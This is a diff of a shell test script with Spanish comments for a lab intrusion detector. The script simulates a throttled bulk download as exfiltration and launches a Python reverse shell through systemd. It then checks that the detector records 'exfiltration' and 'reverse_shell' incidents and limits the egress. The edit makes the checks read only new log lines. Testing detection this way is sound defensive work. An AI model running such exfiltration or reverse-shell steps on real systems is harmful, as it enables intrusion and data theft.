@@ -142,12 +142,14 @@ a = read(); time.sleep(10); print(int((read() - a) / 10))
 PY"
 }
 T0=$(date +%s)
+N0=$(vm "wc -l < /var/lib/arx/incidents.jsonl")   # solo cuenta lo de ahora: el registro guarda pasadas anteriores
 att "systemctl stop arxlab-dl 2>/dev/null; systemd-run -q --unit=arxlab-dl --collect \
     curl -s --limit-rate 5M -o /dev/null http://$V:$PORT/dump"
 sleep 15
 r0=$(rate); echo "    salida del servicio: $((r0 / 1024)) KB/s"
 check "la descarga sale a ~5 MB/s" test "$r0" -gt 3000000
-check "incidente de exfiltración (alto)" waitfor 1200 vm "grep '\"finding_kind\": \"exfiltration\"' /var/lib/arx/incidents.jsonl | grep -q '$SVC'"
+check "incidente de exfiltración (alto)" waitfor 1200 vm "tail -n +$((N0 + 1)) /var/lib/arx/incidents.jsonl | \
+    grep '\"finding_kind\": \"exfiltration\"' | grep -q '$SVC'"
 echo "    (detectado a los $(( $(date +%s) - T0 )) s; dos ventanas de 5 min por encima de lo aprendido)"
 check "su salida, limitada en el núcleo" waitfor 30 vm "nft list chain inet arx exfil | grep -q 'arx-exfil-'"
 sleep 12
@@ -172,6 +174,7 @@ while True:
     c, _ = s.accept(); time.sleep(300)
 '"
 sleep 2
+N1=$(vm "wc -l < /var/lib/arx/incidents.jsonl")
 vm "cat > /srv/arxlab-net/rs.py <<'PY'
 import os, socket, sys, time
 time.sleep(20)                       # corre ya: nada se ejecuta después (el barrido de procesos no ve nada nuevo)
@@ -185,7 +188,8 @@ PY
 mkdir -p /srv/arxlab-net; chmod a+rx /srv/arxlab-net /srv/arxlab-net/rs.py; rm -f /run/arxlab-rs.t
 systemctl stop arxlab-rs 2>/dev/null; systemd-run -q --unit=arxlab-rs --collect python3 /srv/arxlab-net/rs.py $A"
 check "la reverse shell conecta" waitfor 40 vm "test -s /run/arxlab-rs.t"
-check "incidente de reverse shell" waitfor 40 vm "grep '\"finding_kind\": \"reverse_shell\"' /var/lib/arx/incidents.jsonl | grep -q '$A'"
+check "incidente de reverse shell" waitfor 40 vm "tail -n +$((N1 + 1)) /var/lib/arx/incidents.jsonl | \
+    grep '\"finding_kind\": \"reverse_shell\"' | grep -q '$A'"
 lat=$(vm "python3 - <<'PY'
 import json, datetime
 t = float(open('/run/arxlab-rs.t').read())
